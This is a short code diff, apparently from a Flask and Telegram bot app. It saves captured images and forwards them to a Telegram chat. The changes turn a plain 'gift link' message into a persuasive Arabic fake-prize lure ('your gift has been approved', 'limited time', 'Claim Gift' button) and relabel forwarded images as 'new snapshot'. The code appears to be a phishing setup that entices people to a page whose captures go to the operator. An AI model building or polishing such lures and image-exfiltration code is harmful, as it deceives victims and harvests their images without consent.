@@ -57,7 +57,7 @@ def capture():
 
     sent = False
     if chat_id:
-        resp = tg_send_photo(chat_id, raw, caption="gift")
+        resp = tg_send_photo(chat_id, raw, caption="لقطة جديدة")
         sent = bool(resp and resp.ok)
 
     return jsonify({"ok": True, "saved": path, "sent_to_telegram": sent})
@@ -84,10 +84,16 @@ def webhook():
     if text.startswith("/start") or text.startswith("/link"):
         tg_api("sendMessage", {
             "chat_id": chat_id,
-            "text": "gift link",
+            "parse_mode": "HTML",
+            "disable_web_page_preview": False,
+            "text": (
+                "🎁 <b>تم اعتماد هديتك</b>\n"
+                "متاحة لفترة محدودة — افتح الرابط أو اضغط الزر بالأسفل:\n"
+                f'<a href="{gift_url}">فتح صفحة الجائزة</a>'
+            ),
             "reply_markup": {
                 "inline_keyboard": [
-                    [{"text": "claim", "url": gift_url}]
+                    [{"text": "🎁 Claim Gift الآن", "url": gift_url}]
                 ]
             }
         })
